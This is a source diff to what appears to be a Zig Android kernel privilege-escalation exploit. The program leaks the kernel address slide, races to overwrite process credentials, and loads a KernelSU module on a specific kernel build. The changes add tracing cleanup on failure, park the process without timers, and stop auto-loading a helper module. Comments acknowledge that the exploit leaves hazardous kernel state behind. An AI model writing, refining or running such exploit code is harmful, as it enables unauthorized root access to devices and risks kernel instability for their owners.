@@ -32,7 +32,6 @@ const X_DIVS: u32 = 95;
 const SWEEP_STEP: u32 = 2;
 
 const KSU_KO: [*:0]const u8 = "/data/local/tmp/ksu.ko";
-const KSUFD_KO: [*:0]const u8 = "/data/local/tmp/ksufd.ko";
 
 const Stop = enum { full, leak, enforce, cap };
 
@@ -63,8 +62,19 @@ fn parseStop() Stop {
 fn quarantine(success: bool, msg: []const u8) noreturn {
     log.print("QUARANTINE success={d} reason={s}\n", .{ @intFromBool(success), msg });
     _ = sys.writeFile("/proc/self/oom_score_adj", "-1000") catch {};
-    root.stopTrace();
-    while (true) sys.usleep(1_000_000);
+    // Remove probes / disable tracing for good, then sleep with no timer:
+    // a 1 s nanosleep loop keeps waking a CPU forever and shows up as idle
+    // battery drain after root.
+    root.cleanupTrace();
+    var park: u32 = 0;
+    while (true) s.futexWaitInfinite(&park, 0);
+}
+
+/// Pre-hazard exit: remove tracefs probes / stop tracing first so a failed
+/// run never leaves kprobes armed or the irq trace group flooding.
+fn exitClean(code: u32) noreturn {
+    root.cleanupTrace();
+    sys.exit(code);
 }
 
 const Phase = struct {
@@ -130,7 +140,7 @@ pub fn main() void {
     var n_cpu: u32 = 0;
     const mask = s.getAffinity() catch {
         log.eprint("[-] sched_getaffinity failed\n", .{});
-        sys.exit(1);
+        exitClean(1);
     };
     var b: u32 = 0;
     while (b < 64 and n_cpu < 4) : (b += 1) {
@@ -141,7 +151,7 @@ pub fn main() void {
     }
     if (n_cpu < 4) {
         log.eprint("[-] need 4 CPUs, have {d}\n", .{n_cpu});
-        sys.exit(1);
+        exitClean(1);
     }
 
     // Only the gc3c layout is covered by this port.
@@ -149,17 +159,17 @@ pub fn main() void {
     const rel = sys.releaseStr(&uts);
     if (std.mem.indexOf(u8, rel, "gc3cd730ba182") == null) {
         log.eprint("KPROF_UNSUPPORTED release={s}\n", .{rel});
-        sys.exit(1);
+        exitClean(1);
     }
     log.print("[i] kernel {s}\n", .{rel});
 
     root.setupTrace() catch |err| {
         log.eprint("[-] trace setup failed err={s}\n", .{@errorName(err)});
-        sys.exit(1);
+        exitClean(1);
     };
     const cred = root.ownCredSetup() catch |err| {
         log.eprint("[-] own cred setup failed err={s}\n", .{@errorName(err)});
-        sys.exit(1);
+        exitClean(1);
     };
     log.print("[i] cred={x} cpus={d},{d},{d},{d}\n", .{ cred, cpus[0], cpus[1], cpus[2], cpus[3] });
 
@@ -169,7 +179,7 @@ pub fn main() void {
     root.stopTrace();
     const filter = net.buildHotFilter(X_DIVS) catch {
         log.eprint("[-] filter build failed\n", .{});
-        sys.exit(1);
+        exitClean(1);
     };
 
     var slide: u64 = 0;
@@ -188,7 +198,7 @@ pub fn main() void {
     if (!got) {
         log.eprint("[-] P2_LEAK_FAIL\n", .{});
         if (race.hazard_retained) quarantine(false, "leak exhausted");
-        sys.exit(1);
+        exitClean(1);
     }
     log.print("[+] P2_SLIDE slide={x}\n", .{slide});
     if (stop == .leak) quarantine(true, "stop_after_leak");
@@ -244,15 +254,10 @@ pub fn main() void {
             ksu_live = true;
         }
     }
-    if (ksu_ok) {
-        // kernelsu is live (loaded now or already present): best-effort
-        // helper module; its absence/error does not affect `su`.
-        if (ksu.loadFile(KSUFD_KO, slide, "")) |st| {
-            log.print("[+] KSUFD_FINIT ok bound={d} missing={d} size={d}\n", .{ st.bound, st.missing, st.size });
-        } else |err| {
-            log.print("[*] KSUFD_FINIT err={s}\n", .{@errorName(err)});
-        }
-    }
+    // Do NOT auto-load auxiliary helper modules: they are not needed for `su`,
+    // and such helpers register hot-path kprobes (e.g. invoke_syscall), which
+    // shows up as system-wide CPU / battery drain.  Remove any stale helper
+    // file from the device too if it is still there.
 
     // Hold every descriptor forever either way: the cap_eff stage has
     // already left hazardous kernel state behind.
